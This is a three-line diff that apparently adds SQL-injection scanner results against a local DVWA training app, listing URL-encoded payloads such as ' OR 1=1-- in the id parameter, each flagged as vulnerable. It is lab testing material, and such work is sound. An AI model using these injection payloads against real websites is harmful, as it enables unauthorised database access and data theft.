@@ -1,0 +1,3 @@
+[VULNERABLE] http://localhost/DVWA/vulnerabilities/sqli/?id=%27&Submit=Submit
+[VULNERABLE] http://localhost/DVWA/vulnerabilities/sqli/?id=%27+OR+1%3D1--&Submit=Submit
+[VULNERABLE] http://localhost/DVWA/vulnerabilities/sqli/?id=%27%3B--&Submit=Submit
